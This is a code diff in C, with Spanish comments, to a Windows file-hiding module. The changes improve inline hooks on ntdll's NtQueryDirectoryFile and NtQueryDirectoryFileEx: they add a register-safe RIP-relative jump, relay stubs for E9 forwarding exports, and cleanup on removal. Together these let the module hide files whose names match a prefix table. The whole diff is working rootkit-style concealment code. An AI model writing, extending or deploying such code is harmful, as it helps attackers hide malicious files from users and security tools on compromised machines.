@@ -32,6 +32,7 @@ static pNtQueryDirectoryFileEx  g_original_ex   = NULL;
 static pNtQueryDirectoryFileEx  g_trampoline_ex = NULL;
 static BYTE                     g_saved_ex[PATCH_SIZE];
 static BYTE                    *g_relay_ex      = NULL;
+static BYTE                    *g_relay         = NULL;
 
 /* --- Helpers para extraer FileName de cada struct ----------------------- */
 
@@ -194,6 +195,16 @@ static void write_abs_jmp(BYTE *buf, void *target)
     buf[11] = 0xE0;
 }
 
+/* jmp [rip+0] — 14 bytes, does NOT clobber any register.
+   Used for trampoline-to-original jumps where rax holds the syscall number. */
+static void write_rip_jmp(BYTE *buf, void *target)
+{
+    buf[0] = 0xFF;
+    buf[1] = 0x25;
+    *(UINT32 *)(buf + 2) = 0;
+    *(UINT_PTR *)(buf + 6) = (UINT_PTR)target;
+}
+
 /* --- Install / remove --------------------------------------------------- */
 
 int file_hide_install(PrefixTable *table)
@@ -207,30 +218,54 @@ int file_hide_install(PrefixTable *table)
         GetProcAddress(ntdll, "NtQueryDirectoryFile");
     if (!g_original) return -1;
 
-    memcpy(g_saved, (void *)g_original, PATCH_SIZE);
+    BYTE *fn_ptr = (BYTE *)g_original;
+    DWORD oldProt, tmp;
 
-    g_trampoline = (pNtQueryDirectoryFile)
-        VirtualAlloc(NULL, TRAMP_SIZE,
-                     MEM_COMMIT | MEM_RESERVE,
-                     PAGE_EXECUTE_READWRITE);
-    if (!g_trampoline) return -1;
+    if (fn_ptr[0] == 0xE9) {
+        /* E9 forwarding stub (e.g. Win Server 2019 17763) —
+           rewrite the displacement, trampoline = abs JMP to real target */
+        INT32 orig_disp = *(INT32 *)(fn_ptr + 1);
+        void *orig_target = fn_ptr + 5 + orig_disp;
 
-    memcpy((void *)g_trampoline, g_saved, PATCH_SIZE);
-    write_abs_jmp((BYTE *)g_trampoline + PATCH_SIZE,
-                  (BYTE *)g_original + PATCH_SIZE);
+        g_relay = alloc_near(fn_ptr, 64);
+        if (!g_relay) return -1;
 
-    DWORD oldProt;
-    if (!VirtualProtect((void *)g_original, PATCH_SIZE,
-                        PAGE_EXECUTE_READWRITE, &oldProt)) {
-        VirtualFree((void *)g_trampoline, 0, MEM_RELEASE);
-        return -1;
+        write_abs_jmp(g_relay, (void *)HookedNtQueryDirectoryFile);
+        write_abs_jmp(g_relay + 16, orig_target);
+        g_trampoline = (pNtQueryDirectoryFile)(g_relay + 16);
+
+        INT64 delta = g_relay - (fn_ptr + 5);
+        memcpy(g_saved, fn_ptr, PATCH_SIZE);
+
+        if (VirtualProtect(fn_ptr, 5, PAGE_EXECUTE_READWRITE, &oldProt)) {
+            *(INT32 *)(fn_ptr + 1) = (INT32)delta;
+            VirtualProtect(fn_ptr, 5, oldProt, &tmp);
+        }
+    } else {
+        /* Standard syscall stub: normal 16-byte trampoline */
+        memcpy(g_saved, (void *)g_original, PATCH_SIZE);
+
+        g_trampoline = (pNtQueryDirectoryFile)
+            VirtualAlloc(NULL, TRAMP_SIZE,
+                         MEM_COMMIT | MEM_RESERVE,
+                         PAGE_EXECUTE_READWRITE);
+        if (!g_trampoline) return -1;
+
+        memcpy((void *)g_trampoline, g_saved, PATCH_SIZE);
+        write_rip_jmp((BYTE *)g_trampoline + PATCH_SIZE,
+                      (BYTE *)g_original + PATCH_SIZE);
+
+        if (!VirtualProtect((void *)g_original, PATCH_SIZE,
+                            PAGE_EXECUTE_READWRITE, &oldProt)) {
+            VirtualFree((void *)g_trampoline, 0, MEM_RELEASE);
+            return -1;
+        }
+
+        write_abs_jmp((BYTE *)g_original,
+                      (void *)HookedNtQueryDirectoryFile);
+
+        VirtualProtect((void *)g_original, PATCH_SIZE, oldProt, &tmp);
     }
-
-    write_abs_jmp((BYTE *)g_original,
-                  (void *)HookedNtQueryDirectoryFile);
-
-    DWORD tmp;
-    VirtualProtect((void *)g_original, PATCH_SIZE, oldProt, &tmp);
 
     /* --- Hook NtQueryDirectoryFileEx (Windows 10 1709+) ---
        On some builds (e.g. Win Server 2019 17763), the export is a
@@ -281,7 +316,7 @@ int file_hide_install(PrefixTable *table)
                              PAGE_EXECUTE_READWRITE);
             if (g_trampoline_ex) {
                 memcpy((void *)g_trampoline_ex, g_saved_ex, PATCH_SIZE);
-                write_abs_jmp((BYTE *)g_trampoline_ex + PATCH_SIZE,
+                write_rip_jmp((BYTE *)g_trampoline_ex + PATCH_SIZE,
                               (BYTE *)g_original_ex + PATCH_SIZE);
 
                 if (VirtualProtect((void *)g_original_ex, PATCH_SIZE,
@@ -308,7 +343,11 @@ void file_hide_remove(void)
             DWORD tmp;
             VirtualProtect((void *)g_original, PATCH_SIZE, oldProt, &tmp);
         }
-        if (g_trampoline) {
+        if (g_relay) {
+            VirtualFree(g_relay, 0, MEM_RELEASE);
+            g_relay = NULL;
+            g_trampoline = NULL;
+        } else if (g_trampoline) {
             VirtualFree((void *)g_trampoline, 0, MEM_RELEASE);
             g_trampoline = NULL;
         }
